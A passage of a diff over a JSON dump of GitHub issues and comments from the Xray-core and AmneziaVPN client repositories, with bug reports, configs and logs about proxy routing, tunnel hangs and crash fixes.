\"bucket\": \"xxx\",\n                        \"pathStyle\": true\n                    }\n                }\n            }\n        }\n</code></pre></details>\n\n### 客户端日志\n\n无\n\n### 服务端日志\n\n[Warning] transport/internet/xdrive: failed to collect abandoned sessions > transport/internet/xdrive: S3 DELETE answered 412"
-    },
-    {
-     "number": 7741,
-     "title": "升级到 26.12.22 后，出站从 IPv4 优先变为 IPv6 优先（26.11.9 正常）",
-     "is_pr": false,
-     "state": "closed",
-     "created_at": "2026-12-23T00:11:39Z",
-     "updated_at": "2026-12-23T09:02:09Z",
-     "user": "8308600-maker",
-     "url": "https://github.com/XTLS/Xray-core/issues/7741",
-     "body": "### 完整性要求\n\n- [x] 我读完了 issue 模板中的所有注释，确保填写符合要求。\n- [x] 我保证阅读了文档，了解所有我编写的配置文件项的含义，而不是大量堆砌看似有用的选项或默认值。\n- [x] 我提供了完整的配置文件和日志，而不是出于自己的判断只给出截取的部分。\n- [x] 我搜索了 issues, 没有发现已提出的类似问题。\n- [x] 问题在 Release 最新的版本上可以成功复现\n\n### 描述\n\n我设置的是 IPv4 优先出站（domainStrategy: UseIPv4v6），升级到最新版本 26.12.22 之后，变成了 IPv6 优先出站。配置没有改动，重启主机后依旧。退回 26.11.9 后恢复 IPv4 优先。\n\n出问题版本：26.12.22\n正常版本：26.11.9\n环境：Debian 13.8，内核 6.12.122，双栈\n客户端：Surge (iOS)\n\n### 重现方式\n\n1. 在 26.11.9 上设置出站 domainStrategy 为 UseIPv4v6，出站为 IPv4 优先\n2. 升级到 26.12.22，配置不变，出站变为 IPv6 优先\n3. 退回 26.11.9，恢复 IPv4 优先\n\n### 客户端配置\n\n<details><pre><code>\n客户端：Surge (iOS)\n协议：VLESS\n服务器：***:443，TLS\nflow：xtls-rprx-vision\nencryption：mlkem768x25519plus.native.0rtt.***\n传输：XHTTP，mode auto，path ***\nALPN：默认\nXMUX：默认\nTCP Fast Open：关\n</code></pre></details>\n\n### 服务端配置\n\n<details><pre><code>\n// config.json\n{\"log\":{\"access\":\"/var/log/xray/access.log\",\"error\":\"/var/log/xray/error.log\",\"loglevel\":\"warning\"},\"dns\":{},\"api\":{\"tag\":\"api\",\"services\":[\"HandlerService\",\"LoggerService\",\"StatsService\"]},\"stats\":{},\"policy\":{\"levels\":{\"0\":{\"handshake\":2,\"connIdle\":121,\"uplinkOnly\":2,\"downlinkOnly\":5,\"statsUserUplink\":true,\"statsUserDownlink\":true}},\"system\":{\"statsInboundUplink\":true,\"statsInboundDownlink\":true,\"statsOutboundUplink\":true,\"statsOutboundDownlink\":true}},\n\"routing\":{\"domainStrategy\":\"IPIfNonMatch\",\"rules\":[{\"type\":\"field\",\"inboundTag\":[\"api\"],\"outboundTag\":\"api\"},{\"type\":\"field\",\"protocol\":[\"bittorrent\"],\"marktag\":\"ban_bt\",\"outboundTag\":\"block\"},{\"type\":\"field\",\"ip\":[\"geoip:cn\"],\"marktag\":\"ban_geoip_cn\",\"outboundTag\":\"block\"},{\"type\":\"field\",\"domain\":[\"geosite:openai\"],\"marktag\":\"fix_openai\",\"outboundTag\":\"direct\"},{\"type\":\"field\",\"ip\":[\"geoip:private\"],\"outboundTag\":\"block\"}]},\n\"inbounds\":[{\"tag\":\"api\",\"port\":1212,\"listen\":\"127.0.0.1\",\"protocol\":\"dokodemo-door\",\"settings\":{\"address\":\"127.0.0.1\"}}],\n\"outbounds\":[{\"tag\":\"direct\",\"protocol\":\"freedom\",\"settings\":{\"domainStrategy\":\"UseIPv4v6\"}},{\"tag\":\"block\",\"protocol\":\"blackhole\"}]}\n\n// VLESS-XHTTP-TLS-***.json\n{\"inbounds\":[{\"tag\":\"VLESS-XHTTP-TLS-***.json\",\"port\":26413,\"listen\":\"127.0.0.1\",\"protocol\":\"vless\",\"settings\":{\"clients\":[{\"id\":\"***\",\"flow\":\"xtls-rprx-vision\"}],\"decryption\":\"***\"},\"streamSettings\":{\"network\":\"xhttp\",\"xhttpSettings\":{\"host\":\"***\",\"path\":\"***\"}},\"sniffing\":{\"enabled\":true,\"destOverride\":[\"http\",\"tls\"]}}]}\n</code></pre></details>\n\n### 客户端日志\n\n<details><pre><code>\n客户端是 Surge (iOS)，不是 Xray-core，没有 Xray 客户端日志。节点连接正常，问题只是出站的 IPv4/IPv6 优先顺序。\n</code></pre></details>\n\n### 服务端日志\n\n<details><pre><code>\n2026/12/22 15:06:46.117477 [Warning] infra/conf: The \"freedom.domainStrategy\" setting is deprecated and will be removed. For compatibility, its value has been automatically migrated to \"sockopt.domainStrategy\". Please update your config before removal.\n2026/12/22 15:06:46.117535 [Warning] common/errors: This feature \"blackhole\" outbound is deprecated, will be removed soon and being migrated to \"freedom\" outbound with a blocking \"firewall\" rule. Please update your config(s) according to release note and documentation before removal.\n（loglevel 为 warning，如需 debug 日志可以补充）\n</code></pre></details>"
     }
    ],
    "comments": [
+    {
+     "id": 8062324631,
+     "issue": 7767,
+     "issue_title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "created_at": "2026-12-25T09:30:23Z",
+     "user": "ranthe21",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767#issuecomment-8062324631",
+     "body": "Yes mention me when you are done. I have servers to test xicmp and xdns"
+    },
+    {
+     "id": 8062197833,
+     "issue": 7754,
+     "issue_title": "HTTP inbound: Stop reading the response when the client is gone",
+     "created_at": "2026-12-25T09:24:18Z",
+     "user": "yx64",
+     "url": "https://github.com/XTLS/Xray-core/pull/7754#issuecomment-8062197833",
+     "body": "> 罢了吧 http/sock 的设计的作为可信的本地接入服务 实际使用不出问题就行了 go的接口设计诡异\r\n\r\n了解 版本迭代速度太快 同步上游的改动 花了我不少时间\r\n有一个新问题 你有空看下吗 在私密渠道"
+    },
+    {
+     "id": 8062157629,
+     "issue": 7767,
+     "issue_title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "created_at": "2026-12-25T09:22:28Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767#issuecomment-8062157629",
+     "body": "如果之后你可以测试一下它在XICMP和XDNS上的实际表现就更好了"
+    },
+    {
+     "id": 8062135192,
+     "issue": 7767,
+     "issue_title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "created_at": "2026-12-25T09:21:23Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767#issuecomment-8062135192",
+     "body": "I do"
+    },
+    {
+     "id": 8061987821,
+     "issue": 7767,
+     "issue_title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "created_at": "2026-12-25T09:14:27Z",
+     "user": "ranthe21",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767#issuecomment-8061987821",
+     "body": "> 重写一下好了\n\nAre you going to rewrite it, or should I rework this PR? If you do it, I can test it on our busy servers."
+    },
+    {
+     "id": 8061910190,
+     "issue": 7767,
+     "issue_title": "mKCP transport: Don't let one connection's sending block the listener for all others",
+     "created_at": "2026-12-25T09:10:51Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7767#issuecomment-8061910190",
+     "body": "重写一下好了"
+    },
+    {
+     "id": 8061514699,
+     "issue": 7765,
+     "issue_title": "XHTTP client: Limit packet-up uploads without a response",
+     "created_at": "2026-12-25T08:52:08Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7765#issuecomment-8061514699",
+     "body": "这好像是以前删掉的机制来着。。\r\npacket-up不是为这种压力设计的 而且有计划重构"
+    },
+    {
+     "id": 8061260447,
+     "issue": 7754,
+     "issue_title": "HTTP inbound: Stop reading the response when the client is gone",
+     "created_at": "2026-12-25T08:40:03Z",
+     "user": "Fangliding",
+     "url": "https://github.com/XTLS/Xray-core/pull/7754#issuecomment-8061260447",
+     "body": "罢了吧 http/sock 的设计的作为可信的本地接入服务 实际使用不出问题就行了 go的接口设计诡异"
+    },
+    {
+     "id": 8061207955,
+     "issue": 7510,
+     "issue_title": "vless/inbound: apply handshake read deadline before decryption handshake",
+     "created_at": "2026-12-25T08:37:32Z",
+     "user": "ranthe21",
+     "url": "https://github.com/XTLS/Xray-core/pull/7510#issuecomment-8061207955",
+     "body": "We have this problem on our servers too, so I tested this PR merged onto v26.12.22 with the default policy. I opened 500 TCP connections to a VLESS inbound with `decryption` set and sent nothing:\n\n| After 70 seconds | v26.12.22 | With this PR |\n| --- | --- | --- |\n| Connections still open | 500 | 0 |\n| Goroutines | 510 | 10 |\n\nWe saw the same thing on busy servers that use mKCP with VLESS Encryption. Without a deadline, 95% or more of the mKCP connections were stuck waiting for this handshake. With a similar change and a 4-second handshake timeout, it was about 2%.\n\nIf the VLESS timeout shouldn't cover the encryption handshake, a separate timeout for it would solve this for us too.\n\nWe also found a separate mKCP problem on the same servers, and #7767 fixes that one.\n"
+    },
+    {
+     "id": 8054980756,
+     "issue": 7754,
+     "issue_title": "HTTP inbound: Stop reading the response when the client is gone",
+     "created_at": "2026-12-25T03:43:16Z",
+     "user": "yx64",
+     "url": "https://github.com/XTLS/Xray-core/pull/7754#issuecomment-8054980756",
+     "body": "> 感觉有点猎奇了 这是你在什么场景遇到的？\n\n顺着这个问题又查到 HTTP 出站有同类问题，这个更容易遇到：上游代理如果在 CONNECT 的 200 响应里带 `Transfer-Encoding: chunked`（或非零的 `Content-Length`），经它的 HTTPS 连接会全部卡住。\n\n**实际场景**：[Gluetun](https://github.com/passteque/gluetun) 自带的 HTTP 代理，当前稳定版 v3.41.3 就会这样回（passteque/gluetun#3489）。它先 `WriteHeader(200)` 再 `Hijack()`，而 Go 1.26.9 / 1.27.2 之前的 `net/http` 会自动加上这个头。用旧版 Go 编译、写法相同的代理都一样。\n\n取 Gluetun v3.41.3 的 HTTP 代理代码，用 Go 1.25 编译，经它访问 HTTPS：\n\n| | 结果 |\n| --- | --- |\n| curl 直接用该代理 | 正常 |\n| 经 Xray HTTP 出站，v26.11.9 与 v26.12.22 | 卡住直到 curl 超时；curl 退出 40 秒后，Xray 到代理的连接仍未释放 |\n| 同上，去掉下面那行 | 正常 |\n\n**原因**：`proxy/http/client.go` 的 `connectHTTP1` 里有 `defer resp.Body.Close()`，它会把隧道里的数据当作响应正文去读，而此时客户端的数据还没发给代理，双方互相等待。[RFC 9110 §9.3.6](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6) 规定代理不该发这两个头，但客户端也必须忽略它们；Go 的 `http.Transport` 在同样的位置不关闭 `Body`。\n\n**修复**：删掉这一行即可，出错的分支本来就会关闭 `rawConn`。\n\n如果认可，我把它加到这个 PR 里，并补上测试；想分开处理的话我另开。\n"
+    },
+    {
+     "id": 8054048221,
+     "issue": 7754,
+     "issue_title": "HTTP inbound: Stop reading the response when the client is gone",
+     "created_at": "2026-12-25T02:58:06Z",
+     "user": "yx64",
+     "url": "https://github.com/XTLS/Xray-core/pull/7754#issuecomment-8054048221",
+     "body": "> 感觉有点猎奇了 这是你在什么场景遇到的？\n\n不是日常使用中遇到的。我在自己的另一处改动里用了 `http.ReadResponse`，测试时发现提前关闭 `Body` 后，它仍会把剩余的响应读完。后来检查其它用到它的地方，发现 HTTP 入站也有同样的问题，并用 curl 拉 SRS 的 HTTP-FLV 直播流复现了。\n\n实际可能碰到的场景：播放器走 HTTP 代理看 `http://` 的 FLV 直播，关掉播放器后，Xray 仍在后台拉流。确实比较少见，不过改动很小。\n"
+    },
     {
      "id": 8044522314,
      "issue": 7625,
@@ -939,29 +1049,66 @@
      "user": "kmb21y66",
      "url": "https://github.com/XTLS/Xray-core/issues/7428#issuecomment-7989411032",
      "body": "@svlavr @RPRX 发现v26.12.22未完全修复，最内层的文件已经删除成功，但是当s2c和c2s空目录存在时无法删除`streams/<sessionID>`，仍然报错`[Warning] transport/internet/xdrive: failed to collect xxx > transport/internet/xdrive: S3 DELETE answered 412`，需要对子目录也从内到外删除"
-    },
-    {
-     "id": 7986468639,
-     "issue": 7741,
-     "issue_title": "升级到 26.12.22 后，出站从 IPv4 优先变为 IPv6 优先（26.11.9 正常）",
-     "created_at": "2026-12-23T09:02:09Z",
-     "user": "patterniha",
-     "url": "https://github.com/XTLS/Xray-core/issues/7741#issuecomment-7986468639",
-     "body": "> \"dns\":{}\n> \"domainStrategy\":\"UseIPv4v6\"\n\nset domainStrategy but not DNS !\nso this is a duplicate of https://github.com/XTLS/Xray-core/issues/7739, UseIP&timeout=0 -> fallback to AsIs -> your system prefer IPv6"
-    },
-    {
-     "id": 7977081422,
-     "issue": 7741,
-     "issue_title": "升级到 26.12.22 后，出站从 IPv4 优先变为 IPv6 优先（26.11.9 正常）",
-     "created_at": "2026-12-23T02:54:53Z",
-     "user": "vincentng295",
-     "url": "https://github.com/XTLS/Xray-core/issues/7741#issuecomment-7977081422",
-     "body": "No log no fix"
     }
    ]
   },
   "amnezia-vpn/amnezia-client": {
    "issues": [
+    {
+     "number": 3644,
+     "title": "Cascade failure on regular protocol",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-25T10:09:53Z",
+     "updated_at": "2026-12-25T10:09:53Z",
+     "user": "igunner",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3644",
+     "body": "**Title:** Cascade connection fails on Android with non-legacy keys (even when cascade settings are entered manually)\n\n**Description:**\nConfigured a cascade connection for AmneziaWG/WireGuard following the official documentation (v5.1.1.10+): `Cascade endpoint` and `Cascade port` are set on the exit server, and UDP forwarding via `nftables` is configured on the relay server.\n\nOn the primary admin device, the cascade works as expected. However, on the Android client:\n\n- When using a **standard (non-legacy) key**, the cascade connection fails. Furthermore, it **still fails even if `Cascade endpoint` and `Cascade port` are manually entered** in the connection settings on the Android device itself.\n- When using a **Legacy key**, the cascade connection on Android establishes immediately and works properly.\n\n**Steps to reproduce:**\n\n1. Configure `Cascade endpoint` and `Cascade port` on the exit server.\n2. Generate a standard (non-legacy) share key and import it into the AmneziaVPN Android app.\n3. Attempt to connect (or manually enter the relay server IP and port into the cascade settings on Android and try connecting again).\n\n**Expected behavior:**\nNon-legacy profiles on Android should properly apply `Cascade endpoint` and `Cascade port` parameters (both imported and manually configured), matching the behavior of Legacy keys."
+    },
+    {
+     "number": 1996,
+     "title": "Зависание в драйвере раздельного туннелирования при установке соединения (вызов WindowsSplitTunnel::excludeApps)",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2025-11-17T16:07:16Z",
+     "updated_at": "2026-12-25T09:31:29Z",
+     "user": "u07",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/1996",
+     "body": "\n<details>\n\n<summary> In ENGLISH: click to show</summary>\n\n**Hang inside wintun during connection setup (WindowsSplitTunnel::excludeApps)**\n\nSeeing this on two different PCs, Win11 23H2 and 25H2. The service/daemon hangs on connect, randomly, about 1 time out of 10. And once it hangs, only a reboot helps.\n\n* Hit “connect”\n* Infinite loading spinner…\n* CPU load of `AmneziaVPN-service.exe` jumps to ~10%\n* The service becomes non-responsive, can’t kill it via Task Manager, the process stays stuck until reboot\n\nIt hangs inside a syscall, in the kernel (`NtDeviceIoControlFile`). Here:\n\n<img width=\"2559\" height=\"1599\" alt=\"Image\" src=\"https://github.com/user-attachments/assets/d3dc739f-dd92-44b1-aa72-63ece2d57ca5\" />\n\nAnd we get into it from here:\n\n<img width=\"1280\" height=\"799\" alt=\"Image\" src=\"https://github.com/user-attachments/assets/7fd66762-5dcd-4492-9ea5-45984b2f3b30\" />\n\nThis is the exact spot in the code, line 292 — and the call never returns:\n\n\nhttps://github.com/amnezia-vpn/amnezia-client/blob/3d6339e2dd257d9b5d68abe6a77c8007d96dace6/client/platforms/windows/daemon/windowssplittunnel.cpp#L292\n\n```cpp\nbool WindowsSplitTunnel::excludeApps(const QStringList& appPaths) {\n  auto state = getState();\n  if (state != STATE_READY && state != STATE_RUNNING) {\n    logger.warning() << \"Driver is not in the right State to set Rules\"\n                     << state;\n    return false;\n  }\n\n  logger.debug() << \"Pushing new Ruleset for Split-Tunnel \" << state;\n  auto config = generateAppConfiguration(appPaths);\n\n  DWORD bytesReturned;\n  auto ok = DeviceIoControl(m_driver, IOCTL_SET_CONFIGURATION, &config[0],    <------- ЗДЕСЬ\n                            (DWORD)config.size(), nullptr, 0, &bytesReturned,\n                            nullptr);\n  if (!ok) {\n    auto err = GetLastError();\n    WindowsUtils::windowsLog(\"Set Config Failed:\");\n    logger.error() << \"Failed to set Config err code \" << err;\n    return false;\n  }\n  logger.debug() << \"New Configuration applied: \" << stateString();\n  return true;\n}\n```\n\nThis uploads the WG config into the driver — more specifically, it pushes the app whitelist for split-tunneling. That’s why AmneziaWG works fine with the same Warp configs: there’s no split-tunnel exclusion logic there.\n\nSo the driver hangs, and the service calling it hangs right after.\n\nNow the question is what exactly the driver doesn’t like in the config buffer so it gets stuck sometimes. \n\nI didn’t dive deep, but maybe the `config` buffer needs alignment, or the driver expects a null terminator?\n\nFeels like a big chunk of “Windows won’t connect / spinner forever” issues might be the same root cause.\n\n\n\n\n---------------\n\n\n\n\n</details>\n\nНаблюдаю такое независимо на двух компьютерах Win11 23h2 и 25h2. Служба-демон зависает при подключении рандомно 1 раз из 10. И если зависла, помогает только перезагрузка.\n\n- Жмём подключиться, \n- Наблюдаем бесконечное колесо загрузки...\n- Нагрузка на процессор от AmneziaVPN-service.exe возрастает до 10%\n- Служба становится неотзывчивой, прибить её через диспетчер нельзя, процесс остаётся висеть в памяти, снимается только перезагрузкой.\n\nЗависает внутри syscall, в ядре (NtDeviceIOControlFile). Вот здесь:\n\n<img width=\"2559\" height=\"1599\" alt=\"Image\" src=\"https://github.com/user-attachments/assets/d3dc739f-dd92-44b1-aa72-63ece2d57ca5\" />\n\nПриходим мы в него отсюда:\n\n<img width=\"1280\" height=\"799\" alt=\"Image\" src=\"https://github.com/user-attachments/assets/7fd66762-5dcd-4492-9ea5-45984b2f3b30\" />\n\nВот это место в исходниках, строка 292, из которой мы уже не возвращаемся:\n\nhttps://github.com/amnezia-vpn/amnezia-client/blob/3d6339e2dd257d9b5d68abe6a77c8007d96dace6/client/platforms/windows/daemon/windowssplittunnel.cpp#L292\n\n```cpp\nbool WindowsSplitTunnel::excludeApps(const QStringList& appPaths) {\n  auto state = getState();\n  if (state != STATE_READY && state != STATE_RUNNING) {\n    logger.warning() << \"Driver is not in the right State to set Rules\"\n                     << state;\n    return false;\n  }\n\n  logger."
+    },
+    {
+     "number": 3642,
+     "title": "feat(windows): app split tunneling \"Via VPN\" mode",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-25T08:54:58Z",
+     "updated_at": "2026-12-25T08:55:39Z",
+     "user": "M-II-M",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3642",
+     "body": "Windows only supported excluding apps from the VPN. The split tunnel driver now gets the adapter addresses swapped plus a high-metric fallback default route, so only the listed apps go through the VPN (AWG, WireGuard, XRay, OpenVPN; IKEv2 keeps sending all traffic through the VPN)."
+    },
+    {
+     "number": 3641,
+     "title": "Иконка в трее",
+     "is_pr": false,
+     "state": "open",
+     "created_at": "2026-12-25T08:07:50Z",
+     "updated_at": "2026-12-25T08:07:50Z",
+     "user": "ferdinand-II",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3641",
+     "body": "Цвет иконки бы сменить при коннекте,а то белая как то неразбери"
+    },
+    {
+     "number": 3611,
+     "title": "Update in NixOS repo",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-12-20T09:32:16Z",
+     "updated_at": "2026-12-25T07:34:23Z",
+     "user": "dsenj8yer",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3611",
+     "body": "Please, update client in NixOS repo.\nLatest stable release in there is 4.8.15.4, unstable is 5.0.3.0. But on github its 5.1.1.10"
+    },
     {
      "number": 3640,
      "title": "feat(windows): app split tunneling \"Via VPN\" mode",
@@ -1324,42 +1471,18 @@
      "user": "khasanovbi",
      "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3626",
      "body": "**Describe the bug**\n\n`AmneziaVPN-service` segfaulted when the client dropped its connection attempt and immediately started a new one while the daemon was still activating the previous one. In my case this happened about 45 seconds after resuming from suspend.\n\nIt looks like the same class of bug as #2637 (macOS): a `DaemonLocalServerConnection` is destroyed while its own `readData()` is still on the stack.\n\nWhat the log shows, together with the 5.1.1.10 source:\n\n1. Connection A sends `activate`. `DaemonLocalServerConnection::readData()` -> `parseCommand()` -> `Daemon::activate()` -> `WireguardUtilsLinux::updatePeer()` -> `uapiCommand()`.\n2. `uapiCommand()` waits for the reply with `QCoreApplication::processEvents(QEventLoop::AllEvents, 100)`, so other events are handled in the middle of the activation.\n3. The client disconnects A and opens connection B. The daemon logs `New connection received`, then `Connection released` for A (`deleteLater()` is connected to `QLocalSocket::disconnected`).\n4. B's `status` and `activate` commands run nested inside A's activation. Both activations finish (`Connection status: 1` is logged twice).\n5. The stack unwinds back into `readData()` of the already deleted A, which goes on using `m_buffer` / `m_socket`. The service crashes in libc within a millisecond.\n\nSteps 1-4 are visible in the log. Step 5 is my conclusion from the code: I have not symbolized the service core dump.\n\n**To Reproduce**\n\nSeen once, I don't have a reliable reproducer. The sequence was:\n\n1. Connect to a self-hosted AmneziaWG server, KillSwitch enabled.\n2. Suspend the laptop and resume it.\n3. While the client is reconnecting, a new connection attempt starts before the previous activation has finished.\n\n**Expected behavior**\n\nA second `activate` during an activation is queued or rejected, and a connection object is not destroyed while it is handling a command.\n\n**Log files**\n\n```\n11:23:11.229 DaemonLocalServer : New connection received\n11:23:11.229 DaemonLocalServerConnection : Connection created\n             Restarting systemd-resolved.service\n             Flush dns completed\n11:23:11.401 DaemonLocalServerConnection : Connection released\n11:23:11.402 DaemonLocalServerConnection : Read Data\n11:23:11.402 DaemonLocalServerConnection : Command received: status\n11:23:11.402 DaemonLocalServerConnection : Command received: activate\n11:23:11.402 Daemon : Activating interface\n11:23:11.402 WireguardUtilsLinux : Configuring peer [REDACTED] via [REDACTED]\n11:23:11.403 LinuxRouteMonitor : Adding route to 0.0.0.0/1\n11:23:11.403 LinuxRouteMonitor : Adding route to 128.0.0.0/1\n11:23:11.403 Daemon : Connection status: 1\n11:23:11.403 LinuxRouteMonitor : Adding route to 0.0.0.0/1\n11:23:11.403 LinuxRouteMonitor : Adding route to 128.0.0.0/1\n11:23:11.404 Daemon : Connection status: 1\nkernel: AmneziaVPN-serv[1614]: segfault at 5b1957a7aac6 ip 00007fcd8bf971e4 sp 00007ffe04e7bca8 error 4 in libc.so.6\nsystemd: AmneziaVPN.service: Main process exited, code=dumped, status=11/SEGV\n```\n\n**Desktop**\n - OS: Ubuntu 26.04.1 LTS, x86_64, kernel 7.0, GNOME on Wayland\n - Version: 5.1.1.10 (c71e65d)\n\n**Additional context**\n\n`daemonlocalserverconnection.cpp` on `dev` is identical to 5.1.1.10 (checked 2026-12-23).\n\nPossible fixes: guard `readData()` with a `QPointer` to `this` after `parseCommand()`, and wait for the UAPI reply without `processEvents()` (e.g. `waitForReadyRead()`), or reject re-entrant `activate` calls.\n"
-    },
-    {
-     "number": 3624,
-     "title": "fix(AVPN-63): xray builtin dns",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-23T07:55:54Z",
-     "updated_at": "2026-12-23T09:48:42Z",
-     "user": "yp-amnezia",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3624",
-     "body": "## Problem\r\n\r\nOn Linux, XRay (VLESS) stops resolving DNS on some networks: cached sites open, new ones don't, apps outside the browser fail. tun2socks hands every DNS query to xray as a separate UDP flow, and xray opened a separate VLESS connection for each one and kept it for 60 s. Normal browsing produces hundreds of short connections to one server port, and providers that throttle such bursts drop DNS first.\r\n\r\n## Fix\r\n\r\nPort 53 from the SOCKS inbound now goes to xray's DNS outbound. A/AAAA are answered by the builtin resolver, which reaches the configured DNS through the proxy over one shared link. HTTPS/SVCB get an empty answer, other types go to the original DNS server through the proxy. The resolver's own queries follow the same outbound as SOCKS traffic, and generated tags get a suffix if already taken. Configs with their own `dns` section or a balancer are left as is. Linux only for now."
-    },
-    {
-     "number": 3625,
-     "title": "fix: limit systemd-journald disk usage to 100M during host setup",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-23T09:22:14Z",
-     "updated_at": "2026-12-23T09:24:48Z",
-     "user": "zGoSu",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/pull/3625",
-     "body": "Caps `systemd-journald` disk usage at `100M` via `/etc/systemd/journald.conf.d/99-amnezia.conf` during host preparation.\n\nAmneziaVPN already configures log rotation for its Docker containers, but host system logs remain uncapped (up to 10% of disk space by default). On entry-level VPS instances with 5–10 GB storage, background SSH brute-force logs can gradually exhaust free space.\n\nUses a drop-in config to avoid modifying `/etc/systemd/journald.conf` directly and skips the change if `SystemMaxUse` is already set."
-    },
-    {
-     "number": 3168,
-     "title": "[Windows 11 25H2] AmneziaWG tunnel service fails to create Wintun adapter (error 3 / Code 31)",
-     "is_pr": false,
-     "state": "open",
-     "created_at": "2026-09-14T10:23:39Z",
-     "updated_at": "2026-12-23T05:59:52Z",
-     "user": "downlimit",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3168",
-     "body": "## Environment\n\n- Windows 11 Home 25H2, build 26200.9278, x64\n- AmneziaVPN 5.0.1.5 (current stable Windows asset)\n- Protocol: AmneziaWG\n- Split tunneling was enabled during the two captured failures\n- `wintun.dll`: 0.14.1, valid signature\n- installed `wintun.sys`: 0.14.0.0, valid WHCP signature\n\n## Problem\n\nClicking **Connect** starts a temporary `Amnezia VPN (tunnel)` service, but no\nAmnezia adapter is created. The UI eventually returns to the disconnected state.\nRepeated attempts may leave or recreate multiple tunnel devices; recovery has\npreviously required restarting `AmneziaVPN-service` and manually removing a\n`tun2...` device in Device Manager.\n\nThis is the same failure signature as #1564, but it is still reproducible on the\ncurrent stable Windows release 5.0.1.5.\n\n## Captured timeline\n\nTwo consecutive failures on 2026-09-14:\n\n1. 12:49:38 — SCM Event 7045 installs `Amnezia VPN (tunnel)`.\n2. 12:49:54 — SCM Event 7024: service-specific error 3,\n   `The system cannot find the path specified`.\n3. 12:53:06 — another tunnel service is installed.\n4. 12:53:22 — the same service-specific error 3.\n\nThe first failure occurred before another VPN client was started, so concurrent\nVPN routing is not required to reproduce the failure.\n\n`setupapi.dev.log` records cleanup against a Wintun device after each failure:\n\n```text\n>>> [Delete Device - SWD\\WINTUN\\{REDACTED}]\n! dvi: Query-and-Remove failed: 0x05: CR_INVALID_DEVNODE.\n<<< [Exit status: SUCCESS]\n```\n\nThe earlier successful/partial device-install sequence recorded the same class of\nfailure described in #1564: a newly created Wintun device remained pending with a\nPnP problem. The #1564 log identifies it as problem code `0x1F`\n(`CM_PROB_FAILED_ADD`) with problem status `0xC00002F0`\n(`STATUS_OBJECTID_NOT_FOUND`).\n\n## Control test: Wintun itself works\n\nTo separate Windows driver corruption from the Amnezia tunnel-service path, the\nexact installed `C:\\Program Files\\AmneziaVPN\\wintun.dll` was called directly,\nelevated, while the physical network remained unchanged:\n\n```json\n{\n  \"Created\": true,\n  \"Win32Error\": 0\n}\n```\n\nThe empty diagnostic adapter was created without routes or DNS and disappeared\nafter its handle was closed. An existing Wintun adapter from another VPN client\nalso works normally. This indicates that Wintun/PnP can create an adapter on this\nmachine and narrows the failure to the AmneziaWG tunnel-service creation path.\n\n## Security-sensitive logging side effect\n\nThe tunnel is installed with the complete configuration embedded in the Windows\nservice command line. As a result, SCM Event 7045 permanently records values such\nas `PrivateKey` and `HeaderProtectionKey` in the Windows System log.\n\nThe `tun2socks.exe` command line also contains generated SOCKS credentials, which\nWindows copies into `C:\\Windows\\INF\\setupapi.dev.log` as the initiating `cmd:`\nline for device operations.\n\nNo real keys, endpoints, GUIDs, or credentials are included in this report.\nPlease avoid passing secrets through service/process command lines, or redact them\nbefore Windows telemetry and setup logging can persist them.\n\n## Expected behavior\n\n- AmneziaWG should create or adopt one adapter and connect.\n- A failed device creation should remove its partial device and service state.\n- A retry should not create duplicate/orphaned tunnel devices.\n- Tunnel secrets should not be passed through command lines that Windows logs.\n- The UI should surface the underlying PnP error instead of cycling silently.\n\n## Related issues\n\n- #1564 — identical Code 31 / `0xC00002F0` / service error 3 signature\n- #2350 — a new adapter is created on every connection\n- #2931 — desktop client cannot recover or clean up an orphaned VPN session\n"
     }
    ],
    "comments": [
+    {
+     "id": 8062348199,
+     "issue": 1996,
+     "issue_title": "Зависание в драйвере раздельного туннелирования при установке соединения (вызов WindowsSplitTunnel::excludeApps)",
+     "created_at": "2026-12-25T09:31:29Z",
+     "user": "elringus",
+     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/1996#issuecomment-8062348199",
+     "body": "Reproducible on the latest stable release, **5.1.1.10**, on Windows 10 Pro 22H2 (19045), AmneziaWG, app-based split tunneling enabled, Kill Switch disabled.\n\nI've collected approximately three weeks of service logs. Out of 60 split-tunnel ruleset applications, 54 completed successfully, and 6 never completed. On failure, the service stopped progressing at exactly the same point reported above:\n\n```text\nWindowsSplitTunnel : New Network Config Applied || new State: STATE_READY\nWindowsSplitTunnel : Pushing new Ruleset for Split-Tunnel  3\n```\n\nThe WireGuard handshake succeeded and subsequent handshakes continued, but the service became completely unresponsive. Even running `Restart-Service -Name 'AmneziaVPN-service'` as administrator hangs indefinitely (SCM event 7011). The entire machine loses internet connectivity until reboot. After reboot, the same ruleset was applied successfully.\n\n**There are already two PRs addressing the root cause identified in the kernel dump analysis above:**\n\n- #3099\n- #3313 (also includes regression tests)\n\nGiven that the proposed fix has already been successfully tested against a deliberately reproduced process ancestry cycle, could the maintainers please prioritize reviewing and merging one of these PRs? I'd be happy to test an official Windows build containing the fix."
+    },
     {
      "id": 8047357088,
      "issue": 3600,
@@ -1521,20 +1644,22 @@
      "user": "maxxam-hub",
